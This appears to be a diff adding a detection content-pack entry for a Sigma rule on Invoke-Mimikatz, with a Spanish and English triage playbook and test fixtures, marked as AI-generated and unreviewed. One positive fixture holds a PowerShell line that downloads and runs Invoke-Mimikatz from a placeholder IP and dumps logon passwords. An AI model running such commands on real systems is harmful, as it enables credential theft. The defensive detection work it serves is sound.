@@ -1,0 +1,125 @@
+{
+  "rule": {
+    "id": "189e3b02-82b2-4b90-9662-411eb64486d4",
+    "title": "Potential Invoke-Mimikatz PowerShell Script",
+    "level": "high",
+    "status": "test",
+    "author": "Tim Rauch, Elastic (idea)",
+    "path": "windows/powershell/powershell_script/posh_ps_potential_invoke_mimikatz.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/powershell/powershell_script/posh_ps_potential_invoke_mimikatz.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1003"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "El Script Block Logging de PowerShell (Event ID 4104) registró un script con cadenas típicas de Invoke-Mimikatz o de comandos de Mimikatz para extraer credenciales y certificados. Es posible que alguien esté intentando robar credenciales de la memoria o de los almacenes de certificados del equipo.",
+      "what_it_detects": "ScriptBlockText que contiene 'DumpCreds' y 'DumpCerts' a la vez (parámetros de Invoke-Mimikatz), que contiene 'sekurlsa::logonpasswords', o que contiene 'crypto::certificates' junto con 'CERT_SYSTEM_STORE_LOCAL_MACHINE'.",
+      "why_it_matters": "Mimikatz extrae contraseñas en texto claro, hashes y tickets Kerberos de la memoria de LSASS, y puede exportar certificados (ATT&CK T1003, OS Credential Dumping). Con esas credenciales, el atacante puede moverse lateralmente y escalar privilegios.",
+      "triage_steps": [
+        "Revise el ScriptBlockText completo, reconstruya los bloques divididos mediante el ScriptBlockId e identifique qué cadenas coincidieron y si el script se ejecutó en memoria o desde una ruta de archivo.",
+        "Identifique el equipo, el usuario y sus privilegios. Verifique si la sesión estaba elevada o se ejecutó como SYSTEM.",
+        "Revise la creación de procesos en el equipo en +/- 15 minutos: proceso padre de powershell.exe, su CommandLine, download cradles (IEX, DownloadString) y comandos codificados.",
+        "Busque accesos a LSASS (Sysmon Event ID 10 sobre lsass.exe), archivos de volcado o certificados .pfx/.der exportados en el mismo periodo.",
+        "Revise conexiones de red que descargaron el script o exfiltraron resultados, y busque inicios de sesión posteriores con las cuentas almacenadas en caché en este equipo.",
+        "Confirme con el equipo de seguridad si hay una prueba de penetración o un ejercicio de red team autorizado que cubra este equipo, este usuario y este horario."
+      ],
+      "false_positives": [
+        "Pruebas de penetración, ejercicios de red team o auditorías de credenciales autorizadas que usan Mimikatz o Invoke-Mimikatz.",
+        "Laboratorios de capacitación o pruebas de detección (por ejemplo, atomic tests) que ejecutan el script de forma intencional.",
+        "Herramientas de seguridad o investigadores que analizan o cargan scripts que contienen estas cadenas como texto."
+      ],
+      "response_steps": [
+        "Si ninguna prueba autorizada lo explica, aísle el equipo mediante el EDR y conserve la evidencia volátil, incluidos la memoria y los logs de PowerShell.",
+        "Considere comprometidas todas las cuentas que iniciaron sesión en el equipo. Restablezca sus contraseñas y restablezca krbtgt dos veces si se expuso un administrador de dominio.",
+        "Revoque o vuelva a emitir los certificados cuyas claves privadas estaban en los almacenes exportados.",
+        "Busque las mismas cadenas de ScriptBlockText y los inicios de sesión de las cuentas afectadas en otros equipos. Después, elimine la persistencia y reinstale el equipo si es necesario."
+      ],
+      "severity_rationale": "El nivel alto corresponde porque estas cadenas casi siempre indican una extracción real de credenciales o certificados con Mimikatz, de impacto grave, y el uso autorizado es poco frecuente y fácil de confirmar."
+    },
+    "en": {
+      "summary": "PowerShell Script Block Logging (Event ID 4104) recorded a script that contains strings typical of Invoke-Mimikatz or of Mimikatz credential and certificate dumping commands. Someone may be trying to steal credentials from this host's memory or certificate stores.",
+      "what_it_detects": "ScriptBlockText that contains both 'DumpCreds' and 'DumpCerts' (Invoke-Mimikatz parameters), contains 'sekurlsa::logonpasswords', or contains both 'crypto::certificates' and 'CERT_SYSTEM_STORE_LOCAL_MACHINE'.",
+      "why_it_matters": "Mimikatz extracts plaintext passwords, hashes and Kerberos tickets from LSASS memory and can export certificates (ATT&CK T1003, OS Credential Dumping). Stolen credentials let an attacker move laterally and escalate privileges.",
+      "triage_steps": [
+        "Read the full ScriptBlockText, rebuilding multi-part blocks by ScriptBlockId, and note which strings matched and whether the script ran in memory or from a file path.",
+        "Identify the host, the user and their privileges. Check whether the session was elevated or ran as SYSTEM.",
+        "Pivot to process creation on the host within +/- 15 minutes: find the powershell.exe parent, its CommandLine, any download cradles (IEX, DownloadString) and encoded commands.",
+        "Look for LSASS access (Sysmon Event ID 10 targeting lsass.exe), dump files or exported .pfx/.der certificate files written around the same time.",
+        "Check for network connections that fetched the script or sent output out, and look for later logons that use this host's cached accounts.",
+        "Confirm with the security team whether an authorized penetration test or red team exercise covers this host, user and time window."
+      ],
+      "false_positives": [
+        "Authorized penetration tests, red team exercises or credential audits that use Mimikatz or Invoke-Mimikatz.",
+        "Security training labs or detection tests (for example, atomic tests) that run the script on purpose.",
+        "Security tooling or researchers who scan or load scripts that contain these strings as text."
+      ],
+      "response_steps": [
+        "If no authorized test matches, isolate the host through EDR and keep volatile evidence, including memory and PowerShell logs.",
+        "Treat every account that logged on to the host as compromised. Reset their passwords and reset krbtgt twice if a domain admin was exposed.",
+        "Revoke or reissue any certificates whose private keys were in the exported stores.",
+        "Hunt for the same ScriptBlockText strings and for logons by affected accounts on other hosts, then remove persistence and reimage if needed."
+      ],
+      "severity_rationale": "High fits because these strings almost always mean real Mimikatz credential or certificate dumping, which has severe impact, and authorized use is rare and easy to confirm."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Invoke-Mimikatz loaded in memory and run with sekurlsa::logonpasswords",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0142.andes.example.com",
+          "ScriptBlockId": "3f2a9c1e-7b44-4d2e-9a10-5c8e2f6b1d01",
+          "Path": "",
+          "ScriptBlockText": "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.15/Invoke-Mimikatz.ps1'); Invoke-Mimikatz -Command '\"privilege::debug\" \"sekurlsa::logonpasswords\"'"
+        }
+      },
+      {
+        "description": "Invoke-Mimikatz function body with DumpCreds and DumpCerts parameters",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "SRV-FS01.andes.example.com",
+          "ScriptBlockId": "8c1d2e3f-0a11-4b22-8c33-9d44e55f6a02",
+          "Path": "C:\\Users\\jperez\\AppData\\Local\\Temp\\im.ps1",
+          "ScriptBlockText": "function Invoke-Mimikatz { [CmdletBinding(DefaultParameterSetName=\"DumpCreds\")] Param( [Parameter(ParameterSetName = \"DumpCreds\")] [Switch]$DumpCreds, [Parameter(ParameterSetName = \"DumpCerts\")] [Switch]$DumpCerts )"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Admin script that lists local machine certificates without Mimikatz commands",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0142.andes.example.com",
+          "ScriptBlockId": "1a2b3c4d-5e6f-4a7b-8c9d-0e1f2a3b4c03",
+          "Path": "C:\\Scripts\\cert-report.ps1",
+          "ScriptBlockText": "# Uses CERT_SYSTEM_STORE_LOCAL_MACHINE location\nGet-ChildItem Cert:\\LocalMachine\\My | Where-Object { $_.NotAfter -lt (Get-Date).AddDays(30) } | Select Subject, NotAfter"
+        }
+      },
+      {
+        "description": "Backup script that mentions DumpCreds only, so the 'all' requirement is not met",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "SRV-BKP01.andes.example.com",
+          "ScriptBlockId": "9e8d7c6b-5a49-4382-a1b0-c9d8e7f6a504",
+          "Path": "C:\\Ops\\backup.ps1",
+          "ScriptBlockText": "$DumpCreds = Get-Credential -UserName 'ANDES\\svc_backup' -Message 'Backup account'; Start-Job -ScriptBlock { wbadmin start backup -quiet }"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
